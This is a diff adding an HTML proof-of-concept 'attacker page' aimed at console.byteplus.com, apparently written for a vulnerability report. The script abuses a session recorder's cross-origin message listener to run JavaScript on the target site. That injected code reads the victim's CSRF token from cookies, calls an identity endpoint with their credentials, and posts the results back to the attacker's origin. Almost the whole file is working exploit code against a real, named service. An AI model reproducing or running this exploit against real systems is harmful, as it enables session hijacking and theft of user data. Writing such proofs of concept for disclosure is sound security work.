@@ -1,0 +1,71 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="robots" content="noindex, nofollow">
+<title>Attacker page: DataFinder recorder bridge</title></head>
+<body style="font-family:sans-serif;padding:2em">
+<h1>Attacker page (another origin)</h1>
+<p>Demonstrates: this page makes console.byteplus.com run its JavaScript through the session recorder's <code>message</code> listener. The script makes one read-only API call and passes the answer to this page. Use your own test account. The answer is only shown below; nothing is stored or sent anywhere.</p>
+<button id="go" style="font-size:1.2em;padding:.6em 1.2em">Open</button>
+<pre id="log" style="white-space:pre-wrap;word-break:break-all;font-size:1.1em"></pre>
+<script>
+var ORIGIN = 'https://console.byteplus.com';
+var TARGET = ORIGIN + '/datafinder/project/2428400/event-analysis';
+// Runs in the page itself, on console.byteplus.com
+function injected(attacker) {
+  alert(document.domain);
+  var csrf = (document.cookie.match(/(?:^|; )csrfToken=([^;]+)/) || [])[1];
+  return fetch('/signin/status/identity', { credentials: 'include', headers: { 'X-Csrf-Token': csrf } })
+    .then(function (r) { return r.text(); })
+    .then(function (t) {
+      window.opener.postMessage({ poc: 1, ranOn: location.href, csrfToken: csrf, response: t }, attacker);
+    });
+}
+var MAIN = 'return (' + injected + ')(' + JSON.stringify(location.origin) + ')';
+// Evaluated in the recorder's worker. It takes the first page callback the worker
+// receives and uses its constructor to build a function in the page.
+var INTERCEPT = '(' + function (code) {
+  var P = RecordingManagerImpl.prototype, on = P.on, done = false;
+  P.on = function (ev, fn) {
+    if (typeof fn === 'function' && !done) {
+      done = true;
+      var F = fn.constructor.constructor;
+      new F(code).then(function (g) { return g(); });
+    }
+    return on.call(this, ev, fn);
+  };
+  return function (p, h) { return { path: p, headers: h }; };
+} + ')(' + JSON.stringify(MAIN) + ')';
+
+var log = document.getElementById('log'), w, timer, started;
+function say(s) { log.textContent += s + '\n'; }
+function send(type, payload) {
+  w.postMessage({ topic: 'bytereplay.bridging', message: { type: type, payload: payload || {} } }, ORIGIN);
+}
+window.addEventListener('message', function (e) {
+  if (e.origin !== ORIGIN || e.source !== w || !e.data) return;
+  if (e.data.poc) {
+    say('\nReceived from ' + e.origin + '\n\nranOn: ' + e.data.ranOn + '\n\ncsrfToken: ' + e.data.csrfToken + '\n\n/signin/status/identity:\n' + e.data.response);
+    return;
+  }
+  if (e.data.topic === 'bytereplay.bridging' && e.data.message.type === 'internal.connected' && !started) {
+    started = true;
+    clearInterval(timer);
+    say('console.byteplus.com answered internal.connected to ' + location.origin);
+    send('InitRecorder', { options: { interceptRequest: INTERCEPT } });
+    say('sent InitRecorder');
+    setTimeout(function () {
+      send('StartRecording', { parent: 'x', refType: 'iframe', meta: {} });
+      say('sent StartRecording');
+    }, 300);
+  }
+});
+document.getElementById('go').onclick = function () {
+  w = window.open(TARGET, '_blank');
+  started = false;
+  log.textContent = '';
+  if (!w) return say('popup blocked');
+  say('opened ' + TARGET);
+  clearInterval(timer);
+  timer = setInterval(function () { send('internal.handshake'); }, 300);
+};
+</script>
+</body></html>
